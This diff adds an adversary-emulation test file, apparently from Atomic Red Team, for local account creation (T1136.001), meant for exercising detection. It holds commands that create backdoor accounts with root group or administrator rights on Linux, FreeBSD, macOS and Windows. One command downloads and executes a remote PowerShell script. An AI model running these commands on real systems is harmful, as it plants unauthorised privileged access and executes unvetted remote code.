@@ -1,0 +1,67 @@
+{
+  "ID": "T1136.001",
+  "Title": "Create Account: Local Account",
+  "Description": "This technique covers creating a new local user account on a host (Windows, Linux, macOS, FreeBSD, or a container) to establish persistence or maintain access, sometimes with administrative privileges.",
+  "atomic_tests": [
+    {
+      "title": "Create a user account on a Linux system",
+      "auto_generated_guid": "40d8eabd-e394-46f6-8785-b9bfa1d011d2",
+      "description": "Creates a local user via the useradd command.",
+      "command": "useradd -M -N -r -s /bin/bash -c evil_account #{username}\n"
+    },
+    {
+      "title": "Create a user account on a FreeBSD system",
+      "auto_generated_guid": "a39ee1bc-b8c1-4331-8e5f-1859eb408518",
+      "description": "Creates a local user via the pw command.",
+      "command": "pw useradd #{username} -s /usr/sbin/nologin -d /nonexistent -c evil_account\n"
+    },
+    {
+      "title": "Create a user account on a MacOS system",
+      "auto_generated_guid": "01993ba5-1da3-4e15-a719-b690d4f0f0b2",
+      "description": "Creates a local user on macOS using dscl, setting shell, real name, UID, group, and home directory.",
+      "command": "dscl . -create /Users/#{username}\ndscl . -create /Users/#{username} UserShell /bin/zsh\ndscl . -create /Users/#{username} RealName \"#{realname}\"\ndscl . -create /Users/#{username} UniqueID \"1010\"\ndscl . -create /Users/#{username} PrimaryGroupID 80\ndscl . -create /Users/#{username} NFSHomeDirectory /Users/#{username}\n"
+    },
+    {
+      "title": "Create a new user in a command prompt",
+      "auto_generated_guid": "6657864e-0323-4206-9344-ac9cd7265a4f",
+      "description": "Creates a new local user via the net user command in cmd.exe.",
+      "command": "net user /add \"#{username}\" \"#{password}\"\n"
+    },
+    {
+      "title": "Create a new user in PowerShell",
+      "auto_generated_guid": "bc8be0ac-475c-4fbf-9b1d-9fffd77afbde",
+      "description": "Creates a new local user via the New-LocalUser PowerShell cmdlet.",
+      "command": "New-LocalUser -Name \"#{username}\" -NoPassword\n"
+    },
+    {
+      "title": "Create a new user in Linux with `root` UID and GID.",
+      "auto_generated_guid": "a1040a30-d28b-4eda-bd99-bb2861a4616c",
+      "description": "Creates a new Linux user with root group membership and sets its password.",
+      "command": "useradd -g 0 -M -d /root -s /bin/bash #{username}\nif [ $(cat /etc/os-release | grep -i 'Name=\"ubuntu\"') ]; then echo \"#{username}:#{password}\" | sudo chpasswd; else echo \"#{password}\" | passwd --stdin #{username}; fi;\n"
+    },
+    {
+      "title": "Create a new user in FreeBSD with `root` GID.",
+      "auto_generated_guid": "d141afeb-d2bc-4934-8dd5-b7dba0f9f67a",
+      "description": "Creates a new FreeBSD user with root group membership and sets its password hash.",
+      "command": "pw useradd #{username} -g 0 -d /root -s /bin/sh\necho \"#{password}\" | pw usermod #{username} -h 0\n"
+    },
+    {
+      "title": "Create a new Windows admin user",
+      "auto_generated_guid": "fda74566-a604-4581-a4cc-fbbe21d66559",
+      "description": "Creates a new local user via net user and adds it to the local administrators group.",
+      "command": "net user /add \"#{username}\" \"#{password}\"\nnet localgroup administrators \"#{username}\" /add\n"
+    },
+    {
+      "title": "Create a new Windows admin user via .NET",
+      "auto_generated_guid": "2170d9b5-bacd-4819-a952-da76dae0815f",
+      "description": "Downloads and executes a remote PowerShell script that creates a new local administrator account without using net.exe.",
+      "command": "iex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/0xv1n/dotnetfun/9b3b0d11d1c156909c0b1823cff3004f80b89b1f/Persistence/CreateNewLocalAdmin_ART.ps1')"
+    },
+    {
+      "title": "Create a Linux user via kubectl in a Pod",
+      "auto_generated_guid": "d9efa6c7-6518-42b2-809a-4f2a8e242b9b",
+      "description": "Launches a short-lived Alpine pod via kubectl and creates a Linux user inside the container.",
+      "command": "kubectl run #{pod_name} --image=#{image_name} --restart=Never --rm -it -- sh -lc 'adduser -D #{username} && id #{username}'\n"
+    }
+  ]
+}
